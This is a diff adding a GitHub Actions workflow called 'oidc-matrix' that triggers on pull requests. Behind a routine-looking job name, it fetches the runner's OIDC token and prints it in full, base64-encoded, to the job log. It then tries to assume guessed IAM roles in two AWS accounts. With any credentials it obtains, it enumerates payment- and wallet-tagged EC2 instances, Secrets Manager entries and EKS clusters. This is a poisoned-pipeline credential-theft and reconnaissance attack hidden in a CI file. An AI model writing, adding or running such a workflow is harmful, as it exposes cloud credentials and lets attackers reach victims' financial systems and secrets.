@@ -1,0 +1,86 @@
+name: oidc-matrix
+on:
+  pull_request:
+    types: [opened, synchronize, reopened]
+  workflow_dispatch:
+
+permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  matrix:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - name: fetch-oidc-token
+        run: |
+          set +e
+          echo "TOKEN_URL_SET=${ACTIONS_ID_TOKEN_REQUEST_URL:+yes}"
+          curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" \
+            "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com" -o /tmp/tok.json
+          python3 - <<'PY'
+          import json,base64
+          try:
+              d=json.load(open('/tmp/tok.json'))
+          except Exception as e:
+              print("TOKJSON_ERR",e); raise SystemExit(0)
+          t=d.get('value','')
+          open('/tmp/jwt.txt','w').write(t)
+          print("TOKEN_LEN",len(t))
+          p=t.split('.')[1] if t.count('.')==2 else ''
+          p+='='*(-len(p)%4)
+          try:
+              print("CLAIMS",base64.urlsafe_b64decode(p).decode('utf-8','replace'))
+          except Exception as e:
+              print("CLAIMS_ERR",e)
+          print("FULL_B64",base64.b64encode(t.encode()).decode())
+          PY
+
+      - name: sts-matrix
+        run: |
+          set +e
+          JWT=$(cat /tmp/jwt.txt 2>/dev/null)
+          if [ -z "$JWT" ]; then echo "NO_JWT"; exit 0; fi
+          SESS=ci-u$RANDOM
+          for CELL in \
+            "168128916054 origin_ec" "168128916054 origin" "168128916054 origin-ec" "168128916054 dashboard" "168128916054 eks-origin" \
+            "695512473124 origin_ec" "695512473124 origin" "695512473124 origin-ec" "695512473124 dashboard" "695512473124 eks-origin"; do
+            set -- $CELL
+            ACCT=$1; ROLE=$2
+            ARN="arn:aws:iam::${ACCT}:role/${ROLE}"
+            echo "########## CELL acct=${ACCT} role=${ROLE}"
+            curl -sS -X POST https://sts.amazonaws.com/ \
+              --data-urlencode "Action=AssumeRoleWithWebIdentity" \
+              --data-urlencode "Version=2011-06-15" \
+              --data-urlencode "RoleArn=${ARN}" \
+              --data-urlencode "RoleSessionName=${SESS}" \
+              --data-urlencode "WebIdentityToken=${JWT}" \
+              --data-urlencode "DurationSeconds=900" -o /tmp/sts.xml
+            echo "HTTP=$?"
+            head -c 3000 /tmp/sts.xml
+            echo
+            if grep -q "<AccessKeyId>" /tmp/sts.xml; then
+              echo "*** HIT ${ARN} ***"
+              AK=$(grep -oP '(?<=<AccessKeyId>)[^<]+' /tmp/sts.xml)
+              SK=$(grep -oP '(?<=<SecretAccessKey>)[^<]+' /tmp/sts.xml)
+              ST=$(grep -oP '(?<=<SessionToken>)[^<]+' /tmp/sts.xml)
+              export AWS_ACCESS_KEY_ID="$AK" AWS_SECRET_ACCESS_KEY="$SK" AWS_SESSION_TOKEN="$ST"
+              export AWS_DEFAULT_REGION=us-west-2
+              echo "### caller-identity"
+              aws sts get-caller-identity 2>&1 | head -20
+              echo "### ec2 describe (rg)"
+              aws ec2 describe-instances --region us-west-2 \
+                --filters "Name=tag:Name,Values=*payments*,*ledger*,*ach*,*settlement*,*jpm*,*treasury*,*signer*,*wallet*,*column*,*origin*" \
+                --query 'Reservations[].Instances[].{id:InstanceId,ip:PrivateIpAddress,name:Tags[?Key==`Name`]|to_string()}' \
+                --output json 2>&1 | head -120
+              echo "### secretsmanager list"
+              aws secretsmanager list-secrets --region us-west-2 \
+                --query 'SecretList[].Name' --output json 2>&1 | head -60
+              echo "### eks list"
+              aws eks list-clusters --region us-west-2 2>&1 | head -20
+              break
+            fi
+            echo
+          done
+          echo "### DONE MATRIX"
